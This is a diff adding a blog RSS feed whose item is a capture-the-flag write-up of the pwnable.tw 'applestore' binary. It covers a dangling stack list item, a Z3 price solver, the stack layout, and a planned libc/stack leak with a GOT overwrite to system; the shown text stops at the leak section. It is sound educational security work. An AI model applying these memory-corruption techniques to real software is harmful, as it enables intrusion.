@@ -1,0 +1,407 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<rss xmlns:atom="http://www.w3.org/2005/Atom" version="2.0">
+    <channel>
+      <title>nu1lptr - Reverse Engineering</title>
+      <link>https://shengtuo.me</link>
+      <description>Shengtuo Hu (nu1lptr), security researcher. Writing on program analysis, LLVM, fuzzing and network security.</description>
+      <generator>Zola</generator>
+      <language>en</language>
+      <atom:link href="https://shengtuo.me/tags/reverse-engineering/rss.xml" rel="self" type="application/rss+xml"/>
+      <lastBuildDate>Wed, 23 Dec 2026 22:40:00 -0800</lastBuildDate>
+      <item>
+          <title>applestore</title>
+          <pubDate>Wed, 23 Dec 2026 22:40:00 -0800</pubDate>
+          <author>Shengtuo Hu</author>
+          <link>https://shengtuo.me/blog/pwnable-tw/applestore/</link>
+          <guid>https://shengtuo.me/blog/pwnable-tw/applestore/</guid>
+          <description xml:base="https://shengtuo.me/blog/pwnable-tw/applestore/">&lt;ul&gt;
+&lt;li&gt;applestore (200 pts): &lt;a rel=&quot;noopener external&quot; target=&quot;_blank&quot; href=&quot;https://pwnable.tw/challenge/#7&quot;&gt;https://pwnable.tw/challenge/#7&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;My exploit: &lt;a rel=&quot;noopener external&quot; target=&quot;_blank&quot; href=&quot;https://github.com/h1994st/pwnable/blob/main/pwnable.tw/applestore/exploit.py&quot;&gt;https://github.com/h1994st/pwnable/blob/main/pwnable.tw/applestore/exploit.py&lt;/a&gt;&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;&lt;code&gt;applestore&lt;/code&gt; is a small shopping cart, and the cart is a doubly linked list. The bug is that one of the items in the list is a local variable. In this writeup, we use this dangling item to leak libc, heap and stack addresses, and then use the unlink in &lt;code&gt;delete&lt;/code&gt; to move &lt;code&gt;ebp&lt;/code&gt; into the GOT.&lt;/p&gt;
+&lt;h2 id=&quot;overview&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#overview&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+Overview&lt;/h2&gt;
+&lt;p&gt;The challenge gives us a 32-bit binary and &lt;code&gt;libc_32.so.6&lt;/code&gt; (glibc 2.23).&lt;/p&gt;
+&lt;table&gt;&lt;thead&gt;&lt;tr&gt;&lt;th&gt;Protection&lt;/th&gt;&lt;th&gt;Status&lt;/th&gt;&lt;th&gt;What it means here&lt;/th&gt;&lt;/tr&gt;&lt;/thead&gt;&lt;tbody&gt;
+&lt;tr&gt;&lt;td&gt;RELRO&lt;/td&gt;&lt;td&gt;Partial&lt;/td&gt;&lt;td&gt;the GOT is writable&lt;/td&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td&gt;Canary&lt;/td&gt;&lt;td&gt;Yes&lt;/td&gt;&lt;td&gt;a plain stack overflow would not be enough&lt;/td&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td&gt;NX&lt;/td&gt;&lt;td&gt;Yes&lt;/td&gt;&lt;td&gt;no shellcode on the stack&lt;/td&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td&gt;PIE&lt;/td&gt;&lt;td&gt;No&lt;/td&gt;&lt;td&gt;the GOT and &lt;code&gt;myCart&lt;/code&gt; are at fixed addresses&lt;/td&gt;&lt;/tr&gt;
+&lt;/tbody&gt;&lt;/table&gt;
+&lt;p&gt;The menu has five useful options: list the devices, &lt;code&gt;add&lt;/code&gt;, &lt;code&gt;delete&lt;/code&gt;, &lt;code&gt;cart&lt;/code&gt; and &lt;code&gt;checkout&lt;/code&gt;. Each item in the cart looks like this:&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;c&quot;&gt;&lt;code data-lang=&quot;c&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;struct&lt;/span&gt;&lt;span&gt; item &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;{&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;  char&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;        *&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;name&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;;&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;   // +0x0&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;  int&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;          price&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;;&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;  // +0x4&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;  struct&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt; item &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;*&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;next&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;;&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;   // +0x8&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;  struct&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt; item &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;*&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;prev&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;;&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;   // +0xc&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;};&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;struct&lt;/span&gt;&lt;span&gt; item myCart&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;;&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;    // 0x0804b068, a dummy head in .bss&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;code&gt;add&lt;/code&gt; allocates an item with &lt;code&gt;malloc&lt;/code&gt; and appends it to the list, &lt;code&gt;cart&lt;/code&gt; walks the list and prints every item, and &lt;code&gt;delete&lt;/code&gt; unlinks the item at the given index.&lt;/p&gt;
+&lt;h2 id=&quot;the-bug&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#the-bug&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+The Bug&lt;/h2&gt;
+&lt;p&gt;&lt;code&gt;checkout&lt;/code&gt; has a hidden bonus. If the total is exactly $7174, it adds an &quot;iPhone 8&quot; for $1:&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;c&quot; data-name=&quot;checkout (decompiled)&quot;&gt;&lt;code data-lang=&quot;c&quot; data-name=&quot;checkout (decompiled)&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;struct&lt;/span&gt;&lt;span&gt; item item&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;;&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;  // ebp-0x20, a local variable!&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;int&lt;/span&gt;&lt;span&gt; total &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;=&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; cart&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;();&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3 z-i&quot;&gt;if&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; (&lt;/span&gt;&lt;span&gt;total &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;==&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt; 7174&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;) {&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;  puts&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;*: iPhone 8 - $1&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;);&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;  asprintf&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&amp;amp;&lt;/span&gt;&lt;span&gt;item&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span&gt;name&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;, &amp;quot;&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;%s&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;, &amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;iPhone 8&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;);&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;  item&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span&gt;price&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; =&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt; 1&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;;&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;  insert&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&amp;amp;&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;item&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;);&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-9&quot;&gt;  total&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;++;&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;}&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;The other items come from &lt;code&gt;malloc&lt;/code&gt;, but this one is on the stack of &lt;code&gt;checkout&lt;/code&gt;. After &lt;code&gt;checkout&lt;/code&gt; returns, its address is still in the list.&lt;/p&gt;
+&lt;p&gt;To reach this path, we need a combination of prices that adds up to 7174. We can ask &lt;a rel=&quot;noopener external&quot; target=&quot;_blank&quot; href=&quot;https://github.com/Z3Prover/z3&quot;&gt;Z3&lt;/a&gt; to find one:&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;python&quot;&gt;&lt;code data-lang=&quot;python&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3 z-i&quot;&gt;from&lt;/span&gt;&lt;span&gt; z3&lt;/span&gt;&lt;span class=&quot;z-3 z-i&quot;&gt; import&lt;/span&gt;&lt;span&gt; Ints&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;,&lt;/span&gt;&lt;span&gt; Solver&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;,&lt;/span&gt;&lt;span&gt; sat&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;prices&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; = [&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;199&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;,&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt; 299&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;,&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt; 499&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;,&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt; 399&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;,&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt; 199&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;]&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;  # device 1 to 5&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;counts&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; =&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; Ints&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;iphone6 iphone6_plus ipad_air2 ipad_mini3 ipod_touch&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;s&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; =&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; Solver&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;()&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;s&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;add&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;([&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;c&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; &amp;gt;=&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt; 0&lt;/span&gt;&lt;span class=&quot;z-3 z-i&quot;&gt; for&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; c&lt;/span&gt;&lt;span class=&quot;z-3 z-i&quot;&gt; in&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; counts&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;])&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;s&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;add&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;sum&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;p&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; *&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; c&lt;/span&gt;&lt;span class=&quot;z-3 z-i&quot;&gt; for&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;,&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; c&lt;/span&gt;&lt;span class=&quot;z-3 z-i&quot;&gt; in&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; zip&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;prices&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;,&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; counts&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)) ==&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt; 7174&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3 z-i&quot;&gt;assert&lt;/span&gt;&lt;span&gt; s&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;check&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;() ==&lt;/span&gt;&lt;span&gt; sat&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;print&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;s&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;model&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;())&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;blockquote class=&quot;markdown-alert-note&quot;&gt;
+&lt;p&gt;The package name is &lt;code&gt;z3-solver&lt;/code&gt;, not &lt;code&gt;z3&lt;/code&gt;, which is an unrelated package on PyPI.&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;We can run the script without installing anything into the project:&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;shellscript&quot;&gt;&lt;code data-lang=&quot;shellscript&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-12&quot;&gt;uv&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt; run --no-project --with z3-solver python solve.py&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;Output:&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;plain&quot;&gt;&lt;code data-lang=&quot;plain&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;[ipad_air2 = 0,&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt; iphone6 = 0,&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt; ipod_touch = 6,&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt; ipad_mini3 = 0,&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt; iphone6_plus = 20]&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;An iPod Touch and an iPhone 6 have the same price ($199), so I use six iPhone 6 and twenty iPhone 6 Plus ($299) instead: &lt;code&gt;199 * 6 + 299 * 20 = 7174&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;There are many other solutions, but all of them have exactly 26 items. Every price is one dollar less than a multiple of 100, so &lt;code&gt;n&lt;/code&gt; items cost &lt;code&gt;100 * k - n&lt;/code&gt;. To get 7174, &lt;code&gt;n&lt;/code&gt; has to be 26 (126 items would already be too expensive). So, the item on the stack is always the 27th one. Note that, the heap offsets below are for my combination.&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;python&quot;&gt;&lt;code data-lang=&quot;python&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3 z-i&quot;&gt;for&lt;/span&gt;&lt;span&gt; _&lt;/span&gt;&lt;span class=&quot;z-3 z-i&quot;&gt; in&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; range&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;6&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;):&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;    add&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;1&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3 z-i&quot;&gt;for&lt;/span&gt;&lt;span&gt; _&lt;/span&gt;&lt;span class=&quot;z-3 z-i&quot;&gt; in&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; range&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;20&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;):&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;    add&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;2&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;checkout&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;()&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;h2 id=&quot;controlling-the-27th-item&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#controlling-the-27th-item&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+Controlling the 27th Item&lt;/h2&gt;
+&lt;p&gt;&lt;code&gt;handler&lt;/code&gt; runs the menu loop and calls &lt;code&gt;add&lt;/code&gt;, &lt;code&gt;delete&lt;/code&gt;, &lt;code&gt;cart&lt;/code&gt; and &lt;code&gt;checkout&lt;/code&gt; from the same stack depth, so all of them have the same &lt;code&gt;ebp&lt;/code&gt;. The item is at &lt;code&gt;ebp-0x20&lt;/code&gt;. Meanwhile, &lt;code&gt;cart&lt;/code&gt; and &lt;code&gt;delete&lt;/code&gt; read our input into a buffer at &lt;code&gt;ebp-0x22&lt;/code&gt;:&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;c&quot;&gt;&lt;code data-lang=&quot;c&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;char&lt;/span&gt;&lt;span&gt; buf&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;[&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;0x16&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;];&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;       // ebp-0x22&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;my_read&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span&gt;buf&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;,&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt; 0x15&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;);&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;The buffer starts only two bytes below the item. &lt;code&gt;cart&lt;/code&gt; just checks if &lt;code&gt;buf[0]&lt;/code&gt; is &lt;code&gt;y&lt;/code&gt;, and &lt;code&gt;delete&lt;/code&gt; passes the buffer to &lt;code&gt;atoi&lt;/code&gt;. Therefore, we can send &lt;code&gt;y\x00&lt;/code&gt; or &lt;code&gt;2\x00&lt;/code&gt; first, and the next 16 bytes exactly cover &lt;code&gt;name&lt;/code&gt;, &lt;code&gt;price&lt;/code&gt;, &lt;code&gt;next&lt;/code&gt; and &lt;code&gt;prev&lt;/code&gt;.&lt;/p&gt;
+&lt;table&gt;&lt;thead&gt;&lt;tr&gt;&lt;th&gt;Offset&lt;/th&gt;&lt;th&gt;&lt;code&gt;checkout&lt;/code&gt;&lt;/th&gt;&lt;th&gt;&lt;code&gt;cart&lt;/code&gt; / &lt;code&gt;delete&lt;/code&gt;&lt;/th&gt;&lt;th&gt;What we send&lt;/th&gt;&lt;/tr&gt;&lt;/thead&gt;&lt;tbody&gt;
+&lt;tr&gt;&lt;td&gt;&lt;code&gt;ebp-0x22&lt;/code&gt;&lt;/td&gt;&lt;td&gt;&lt;/td&gt;&lt;td&gt;&lt;code&gt;buf[0:2]&lt;/code&gt;&lt;/td&gt;&lt;td&gt;&lt;code&gt;y\x00&lt;/code&gt; or &lt;code&gt;2\x00&lt;/code&gt;&lt;/td&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td&gt;&lt;code&gt;ebp-0x20&lt;/code&gt;&lt;/td&gt;&lt;td&gt;&lt;code&gt;item.name&lt;/code&gt;&lt;/td&gt;&lt;td&gt;&lt;code&gt;buf[2:6]&lt;/code&gt;&lt;/td&gt;&lt;td&gt;fake &lt;code&gt;name&lt;/code&gt;&lt;/td&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td&gt;&lt;code&gt;ebp-0x1c&lt;/code&gt;&lt;/td&gt;&lt;td&gt;&lt;code&gt;item.price&lt;/code&gt;&lt;/td&gt;&lt;td&gt;&lt;code&gt;buf[6:10]&lt;/code&gt;&lt;/td&gt;&lt;td&gt;fake &lt;code&gt;price&lt;/code&gt;&lt;/td&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td&gt;&lt;code&gt;ebp-0x18&lt;/code&gt;&lt;/td&gt;&lt;td&gt;&lt;code&gt;item.next&lt;/code&gt;&lt;/td&gt;&lt;td&gt;&lt;code&gt;buf[10:14]&lt;/code&gt;&lt;/td&gt;&lt;td&gt;fake &lt;code&gt;next&lt;/code&gt;&lt;/td&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td&gt;&lt;code&gt;ebp-0x14&lt;/code&gt;&lt;/td&gt;&lt;td&gt;&lt;code&gt;item.prev&lt;/code&gt;&lt;/td&gt;&lt;td&gt;&lt;code&gt;buf[14:18]&lt;/code&gt;&lt;/td&gt;&lt;td&gt;fake &lt;code&gt;prev&lt;/code&gt;&lt;/td&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td&gt;&lt;code&gt;ebp-0xc&lt;/code&gt;&lt;/td&gt;&lt;td&gt;canary&lt;/td&gt;&lt;td&gt;canary&lt;/td&gt;&lt;td&gt;not reached&lt;/td&gt;&lt;/tr&gt;
+&lt;/tbody&gt;&lt;/table&gt;
+&lt;p&gt;Note that, there is no overflow here. &lt;code&gt;my_read&lt;/code&gt; reads at most &lt;code&gt;0x15&lt;/code&gt; bytes, so the canary is never touched.&lt;/p&gt;
+&lt;h2 id=&quot;step-by-step&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#step-by-step&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+Step by Step&lt;/h2&gt;
+&lt;p&gt;Before going through the exploit, here is the whole process. Every value comes from one run under gdb, with ASLR off. Use the buttons, or the arrow keys after clicking one of them.&lt;/p&gt;
+&lt;figure class=&quot;f-figure f-figure--bare f-wide&quot;&gt;
+&lt;div class=&quot;f-trace&quot; data-f-trace=&quot;trace.json&quot;&gt;&lt;p&gt;This step-by-step memory trace needs JavaScript.&lt;/p&gt;&lt;/div&gt;
+&lt;figcaption&gt;The GOT, myCart, the heap items and the shared stack frame, one dword per row. The binary was loaded with the challenge&#39;s libc; the remote addresses are different, but the offsets are the same.&lt;/figcaption&gt;
+&lt;/figure&gt;
+&lt;h2 id=&quot;leaking-addresses&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#leaking-addresses&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+Leaking Addresses&lt;/h2&gt;
+&lt;p&gt;The binary has no PIE, so we already know the addresses of the GOT and &lt;code&gt;myCart&lt;/code&gt;. However, with ASLR, libc, the heap and the stack are at different addresses in every run. We need all three:&lt;/p&gt;
+&lt;table&gt;&lt;thead&gt;&lt;tr&gt;&lt;th&gt;Leak&lt;/th&gt;&lt;th&gt;What we get&lt;/th&gt;&lt;th&gt;Why we need it&lt;/th&gt;&lt;/tr&gt;&lt;/thead&gt;&lt;tbody&gt;
+&lt;tr&gt;&lt;td&gt;libc&lt;/td&gt;&lt;td&gt;the address of &lt;code&gt;system&lt;/code&gt;&lt;/td&gt;&lt;td&gt;to replace &lt;code&gt;atoi@got&lt;/code&gt;&lt;/td&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td&gt;stack&lt;/td&gt;&lt;td&gt;the shared &lt;code&gt;ebp&lt;/code&gt;&lt;/td&gt;&lt;td&gt;to overwrite the &lt;code&gt;ebp&lt;/code&gt; saved by &lt;code&gt;delete&lt;/code&gt;&lt;/td&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td&gt;heap&lt;/td&gt;&lt;td&gt;the address of item 26&lt;/td&gt;&lt;td&gt;to leak the stack: its &lt;code&gt;next&lt;/code&gt; points to the item on the stack&lt;/td&gt;&lt;/tr&gt;
+&lt;/tbody&gt;&lt;/table&gt;
+&lt;p&gt;The heap address is not used in the final payloads. It is only a step to the stack address, so we have to call &lt;code&gt;cart&lt;/code&gt; twice: the first call leaks libc and heap, and the second one leaks the stack.&lt;/p&gt;
